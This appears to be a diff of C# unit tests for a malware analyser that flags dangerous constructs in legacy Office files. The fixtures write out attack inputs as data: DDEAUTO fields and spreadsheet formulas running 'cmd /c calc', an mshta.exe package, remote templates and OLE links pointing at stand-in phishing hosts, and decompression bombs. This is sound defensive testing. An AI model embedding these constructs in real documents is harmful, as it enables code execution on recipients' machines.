@@ -138,30 +138,149 @@ public sealed class LegacyOfficeTests
         static StaticArtifactAnalysisResult With(string name, byte[] content) => Analyze("a.doc", CompoundFileWriter.Write([new("WordDocument", new byte[5000]), new("_1", Children: [new(name, content)])]));
 
         Assert.Equal(ThreatVerdict.Unknown, With("Contents", [1, 2, 3]).Verdict);
-        Assert.Equal(ThreatVerdict.Benign, With("CONTENTS", [40, 0, 0, 0, 1]).Verdict);
-        Assert.Contains(With("\u0001Ole", [1, 0, 0, 2, 9, 0, 0, 0, 1, .. Encoding.Unicode.GetBytes(Link)]).MatchedRules, r => r.RuleId == "NL-YARA-016");
+        Assert.Equal(ThreatVerdict.Benign, With("CONTENTS", [40, 0, 0, 0, 4, 0, 0, 0, 4, 0, 0, 0, 1, 0, 24, 0, .. new byte[100]]).Verdict);
+        Assert.Equal(ThreatVerdict.Unknown, With("CONTENTS", [40, 0, 0, 0, .. new byte[100]]).Verdict);
+        Assert.Equal(ThreatVerdict.Unknown, With("\u0003OCXDATA", [1, 2, 3]).Verdict);
+        Assert.Equal(ThreatVerdict.Unknown, With("Ctls", [1, 2, 3]).Verdict);
+        Assert.All([Link, @"\\files.phish-test.sbs\share\a.doc"], address =>
+        {
+            Assert.Contains(With("\u0001Ole", [1, 0, 0, 2, 9, 0, 0, 0, 1, .. Encoding.Unicode.GetBytes(address)]).MatchedRules, r => r.RuleId == "NL-YARA-016");
+            Assert.Contains(With("\u0001Ole", [1, 0, 0, 2, 9, 0, 0, 0, 1, .. Encoding.ASCII.GetBytes(address)]).MatchedRules, r => r.RuleId == "NL-YARA-016");
+        });
+        Assert.Equal(ThreatVerdict.Benign, With("\u0001Ole", [1, 0, 0, 2, 9, 0, 0, 0, 1, .. Encoding.Unicode.GetBytes(@"C:\Reports\a.xls")]).Verdict);
+
+        // A name that programs without a mouse click run, and a command in place of a file
+        byte[] Packed(byte kind, string copy) => [0, 0, 0, 0, 2, 0, .. "note.txt\0C:\\a\0"u8, 0, 0, kind, 0, .. kind == 3 ? BitConverter.GetBytes(copy.Length + 1) : [], .. Encoding.ASCII.GetBytes(copy), 0, 2, 0, 0, 0, .. "x="u8];
+        Assert.Contains(With("\u0001Ole10Native", Packed(3, @"C:\run.js.")).MatchedRules, r => r.RuleId == "NL-YARA-017");
+        Assert.Contains(With("\u0001Ole10Native", Packed(1, "mshta.exe a")).MatchedRules, r => r.RuleId == "NL-YARA-002");
+        Assert.Equal(ThreatVerdict.Unknown, With("\u0001Ole10Native", Packed(1, "a.exe")).Verdict);
+    }
+
+    /// <summary>PowerPoint keeps macros and objects as files in its main stream, mostly compressed.</summary>
+    [Fact]
+    public void ObjectsInAPresentation_AreAnalysed()
+    {
+        var project = CompoundFileWriter.Write([new("VBA", Children: [new("_VBA_PROJECT", new byte[100])])]);
+        static byte[] Record(byte instance, byte[] data) => [(byte)(instance << 4), 0, 0x11, 0x10, .. BitConverter.GetBytes(data.Length), .. data];
+        byte[] main = [0x0F, 0, 0xE8, 3, 16, 0, 0, 0, .. new byte[16]];
+
+        Assert.All([Record(1, [.. BitConverter.GetBytes(project.Length), .. Deflate(project)]), Record(0, project)], record =>
+        {
+            var result = Analyze("a.ppt", CompoundFileWriter.Write([new("PowerPoint Document", [.. main, .. record, .. new byte[4096]])]));
+            Assert.Contains(result.Attachments!, a => a.MatchedRules.Any(r => r.RuleId == "NL-YARA-014"));
+            Assert.Equal(ThreatVerdict.Suspicious, result.Verdict);
+        });
+        Assert.Equal(ThreatVerdict.Benign, Analyze("a.ppt", CompoundFileWriter.Write([new("PowerPoint Document", [.. main, .. new byte[5000]])])).Verdict);
+    }
+
+    /// <summary>Data from another program, which can be the command line.</summary>
+    [Fact]
+    public void CommandInAnOldDocument_IsFound()
+    {
+        const string field = "\u0013 DDEAUTO c:\\\\windows\\\\cmd.exe \"/c calc\" \u0014Invoice\u0015";
+        static byte[] Book(string source) => [.. Record(0x809, new byte[16]), .. Record(0x1AE, [1, 0, (byte)source.Length, 0, 0, .. Encoding.Latin1.GetBytes(source)]), .. Record(0x0A, [])];
+
+        Assert.All([Encoding.Latin1, Encoding.Unicode], encoding =>
+        {
+            var result = Analyze("a.doc", CompoundFileWriter.Write([new("WordDocument", [.. new byte[1500], .. encoding.GetBytes(field), .. new byte[4000]])]));
+            Assert.Contains(result.MatchedRules, r => r.RuleId == "NL-YARA-020" && r.MatchedIndicators.Single().EndsWith("\"/c calc\"", StringComparison.Ordinal));
+        });
+        Assert.Contains(Analyze("a.xls", CompoundFileWriter.Write([new("Workbook", Book("cmd\u0003/c calc"))])).MatchedRules, r => r.RuleId == "NL-YARA-020");
+        Assert.Contains(Analyze("a.xls", CompoundFileWriter.Write([new("Workbook", Book("Word.Document.8\u0003https://phish-test.sbs/a.doc"))])).MatchedRules, r => r.RuleId == "NL-YARA-016");
+        Assert.Equal(ThreatVerdict.Benign, Analyze("a.xls", CompoundFileWriter.Write([new("Workbook", Book("Word.Document.8\u0003C:\\a.doc")), new("a", new byte[5])])).Verdict);
+    }
+
+    /// <summary>Programs find an entry in every storage that points to it, and this reader only in the first one.</summary>
+    [Fact]
+    public void EntryThatTwoStoragesShare_LeavesAGap()
+    {
+        var file = CompoundFileWriter.Write([new("WordDocument", new byte[5000]), new("a", Children: [new("x", [1])]), new("b", Children: [])]);
+        int EntryOf(char name) => file.AsSpan().IndexOf((ReadOnlySpan<byte>)[(byte)name, .. new byte[63], 4, 0, 1]);
+        var (a, b) = (EntryOf('a'), EntryOf('b'));
+        Assert.Equal(ThreatVerdict.Benign, Analyze("a.doc", file).Verdict);
+
+        file.AsSpan(a + 76, 4).CopyTo(file.AsSpan(b + 76));
+        Assert.Contains(Analyze("a.doc", file).Findings, f => f.Contains("damaged") && AnalysisGap.IsIn(f));
     }
 
     [Theory]
     [InlineData("a.doc", "<?xml version='1.0'?><?mso-application progid='Word.Document'?><w:wordDocument xmlns:w='http://schemas.microsoft.com/office/word/2003/wordml'><w:docSuppData><w:binData w:name='x.mso'>AAAA</w:binData></w:docSuppData></w:wordDocument>", "NL-YARA-014")]
     [InlineData("a.doc", "<?xml version='1.0'?><w:wordDocument xmlns:w='http://schemas.microsoft.com/office/word/2003/wordml'><w:p><w:instrText>DDEAUTO cmd /c calc</w:instrText></w:p></w:wordDocument>", "NL-YARA-020")]
     [InlineData("a.doc", "<pkg:package xmlns:pkg='http://schemas.microsoft.com/office/2006/xmlPackage'><pkg:part pkg:name='/word/run.js'><pkg:binaryData>eD0x\n</pkg:binaryData></pkg:part></pkg:package>", "NL-YARA-017")]
-    [InlineData("a.doc", "MIME-Version: 1.0\r\nContent-Type: multipart/related; boundary=b\r\n\r\n--b\r\nContent-Type: text/html\r\n\r\n<p>x</p>\r\n--b\r\nContent-Location: file:///C:/editdata.mso\r\nContent-Transfer-Encoding: base64\r\n\r\nQWN0aXZlTWltZQ==\r\n--b--", "NL-YARA-014")]
+    [InlineData("a.doc", "<?xml version='1.0'?><w:wordDocument xmlns:w='http://schemas.microsoft.com/office/word/2003/wordml'><w:docPr><w:attachedTemplate w:val='\\\\files.sign-in.cfd\\share\\a.dotm'/></w:docPr></w:wordDocument>", "NL-YARA-016")]
+    [InlineData("a.xml", "<?xml version='1.0'?><Workbook xmlns='urn:schemas-microsoft-com:office:spreadsheet' xmlns:ss='urn:schemas-microsoft-com:office:spreadsheet'><Cell ss:Formula=\"=cmd|'/c calc'!A0\"/></Workbook>", "NL-YARA-020")]
     public void DocumentAsText_IsReadLikeADocument(string name, string content, string rule) =>
         Assert.Contains(Analyze(name, Encoding.ASCII.GetBytes(content)).MatchedRules, r => r.RuleId == rule);
 
+    /// <summary>The element of the document counts, whatever is in front of it and however its namespace is written.</summary>
+    [Theory]
+    [InlineData("<!-- COMMENT --><p:package xmlns:p='http://schemas.microsoft.com/office/2006/xmlPackage'>")]
+    [InlineData("<p:package xmlns:p='http://schemas.microsoft.com/office/2006/xmlPackag&#101;'>")]
+    public void DocumentAsText_IsRecognisedByItsFirstElement(string start)
+    {
+        var content = $"<?xml version='1.0'?>{start.Replace("COMMENT", new string('x', 20_000), StringComparison.Ordinal)}<p:part p:name='/word/run.js'><p:binaryData>eD0x</p:binaryData></p:part></p:package>";
+
+        Assert.All([Encoding.ASCII, Encoding.Unicode], encoding =>
+            Assert.Equal("run.js", Assert.Single(Analyze("a.doc", [.. encoding.GetPreamble(), .. encoding.GetBytes(content)]).Attachments!).FileName));
+    }
+
+    /// <summary>What a report says is there as it is, and also what formatting has cut into pieces.</summary>
+    [Fact]
+    public void TextOfADocumentInXml_IsSearched()
+    {
+        var result = Analyze("report.xml", Encoding.ASCII.GetBytes("<?xml version='1.0'?><w:wordDocument xmlns:w='http://schemas.microsoft.com/office/word/2003/wordml'><w:body><w:p><w:r><w:t>The file " +
+            "2d711642b726b04401627ca9fbac32f5c8530fb1903cc4db02258717921a4881 calls 203.0.113.7, says soc@fabrikam-security.com</w:t></w:r></w:p><w:p><w:r><w:t>https://portal-login.</w:t></w:r><w:r><w:t>phish-test.sbs/verify?id=1</w:t></w:r></w:p></w:body></w:wordDocument>"));
+
+        Assert.Equal("Office XML Document", result.DetectedFileType);
+        Assert.All([IocType.Sha256, IocType.IpAddress, IocType.Email], type => Assert.Contains(result.CarvedIocs, i => i.Type == type));
+        Assert.Contains(result.CarvedIocs, i => i.Value == Link);
+    }
+
+    /// <summary>Office writes macro projects and objects like this outside its binary formats.</summary>
     [Fact]
     public void WrapperOfAMacroProject_IsOpened()
     {
-        var project = CompoundFileWriter.Write([new("_VBA_PROJECT", new byte[100])]);
-        using var compressed = new MemoryStream();
-        using (var zlib = new System.IO.Compression.ZLibStream(compressed, System.IO.Compression.CompressionLevel.Optimal, leaveOpen: true))
-        {
-            zlib.Write(project);
-        }
+        var project = CompoundFileWriter.Write([new("WordDocument", new byte[5000]), new("VBA", Children: [new("_VBA_PROJECT", new byte[100])])]);
+        var harmless = CompoundFileWriter.Write([new("WordDocument", new byte[5000])]);
 
-        Assert.Equal(project, OfficeXml.Unwrap([.. "ActiveMime"u8, .. new byte[40], .. compressed.ToArray()]));
-        Assert.Equal("ActiveMime x"u8.ToArray(), OfficeXml.Unwrap("ActiveMime x"u8.ToArray()));
+        Assert.Equal(project, OfficeXml.Unwrap(Wrap(project), new AnalysisBudget()));
+        Assert.Equal(project, OfficeXml.Unwrap([.. "ActiveMime"u8, .. new byte[40], .. Deflate(project)], new AnalysisBudget()));
+        Assert.Null(OfficeXml.Unwrap("ActiveMime x"u8.ToArray(), new AnalysisBudget()));
+        Assert.Equal(ThreatVerdict.Unknown, Analyze("a.mso", [.. "ActiveMime"u8, .. new byte[500]]).Verdict);
+
+        // The header says where the data is, so what is in front of it is a decoy
+        Assert.All([Wrap(project), Wrap(project, Deflate(harmless))], wrapped =>
+        {
+            var direct = Analyze("oledata.mso", wrapped);
+            Assert.Equal(("OLE2 Compound Document / MSI", ThreatVerdict.Suspicious, (long)wrapped.Length), (direct.DetectedFileType, direct.Verdict, direct.SizeBytes));
+
+            var data = Convert.ToBase64String(wrapped);
+            Assert.All([WebArchive("", data), WebArchive("X-Info: a\r\n", data), WebArchive($"Invoice 4711\r\nX-Info: {new string('a', 20_000)}\r\n", data), WebArchive("", data, parts: 300),
+                $"<?xml version='1.0'?><w:wordDocument xmlns:w='http://schemas.microsoft.com/office/word/2003/wordml'><w:pict><w:binData w:name='a.png'>iVBORw0KGgo=</w:binData><w:binData w:name='oledata.mso'>{data}</w:binData></w:pict></w:wordDocument>"],
+                document => Assert.Contains(Analyze("a.doc", Encoding.ASCII.GetBytes(document)).Attachments!, a => a is { FileName: "oledata.mso", Verdict: ThreatVerdict.Suspicious }));
+        });
+
+        var many = Analyze("a.mht", Encoding.ASCII.GetBytes(WebArchive("", Convert.ToBase64String(Wrap(project)), parts: 1100)));
+        Assert.Contains(many.Findings, f => f.Contains("more parts than are read"));
+    }
+
+    /// <summary>A few kilobytes can hold hundreds of these, each of which expands to megabytes.</summary>
+    [Fact]
+    public void ManyWrappedFiles_AreUnpackedWithinTheLimits()
+    {
+        var bomb = Convert.ToBase64String(Wrap(new byte[8 * 1024 * 1024]));
+        var beginnings = Convert.ToBase64String([.. "ActiveMime"u8, .. new byte[40], .. Enumerable.Repeat(Deflate(new byte[4 * 1024 * 1024])[..^8], 5).SelectMany(b => b)]);
+        var clock = Stopwatch.StartNew();
+        var before = GC.GetAllocatedBytesForCurrentThread();
+
+        Assert.All([bomb, beginnings], data =>
+        {
+            var parts = string.Concat(Enumerable.Repeat($"<p:part p:name='a.bin'><p:binaryData>{data}</p:binaryData></p:part>", 100));
+            Assert.Equal(ThreatVerdict.Unknown, Analyze("a.xml", Encoding.ASCII.GetBytes($"<p:package xmlns:p='http://schemas.microsoft.com/office/2006/xmlPackage'>{parts}</p:package>")).Verdict);
+        });
+
+        Assert.InRange(GC.GetAllocatedBytesForCurrentThread() - before, 0, 500_000_000);
+        Assert.True(clock.Elapsed < TimeSpan.FromSeconds(10), $"took {clock.Elapsed}");
     }
 
     [Fact]
@@ -223,6 +342,31 @@ public sealed class LegacyOfficeTests
     }
 
     private static StaticArtifactAnalysisResult Analyze(string name, byte[] content) => Analyzer.Analyze(name, content);
+
+    /// <summary>The header of these files says how far behind it the data begins.</summary>
+    private static byte[] Wrap(byte[] project, byte[]? decoy = null)
+    {
+        var header = new byte[50];
+        "ActiveMime"u8.CopyTo(header);
+        BinaryPrimitives.WriteUInt16LittleEndian(header.AsSpan(30), (ushort)(4 + (decoy?.Length ?? 0)));
+        return [.. header, .. decoy ?? [], .. Deflate(project)];
+    }
+
+    private static byte[] Deflate(byte[] content)
+    {
+        using var compressed = new MemoryStream();
+        using (var zlib = new System.IO.Compression.ZLibStream(compressed, System.IO.Compression.CompressionLevel.Optimal, leaveOpen: true))
+        {
+            zlib.Write(content);
+        }
+
+        return compressed.ToArray();
+    }
+
+    private static string WebArchive(string front, string project, int parts = 1) =>
+        $"{front}MIME-Version: 1.0\r\nContent-Type: multipart/related; boundary=b\r\n\r\n" +
+        string.Concat(Enumerable.Repeat("--b\r\nContent-Type: text/html\r\n\r\n<p>x</p>\r\n", parts)) +
+        $"--b\r\nContent-Location: file:///C:/files/oledata.mso\r\nContent-Transfer-Encoding: base64\r\n\r\n{project}\r\n--b--";
 
     private static byte[] Sample(string name) => File.ReadAllBytes(Path.Combine(AppContext.BaseDirectory, "Samples", name));
 
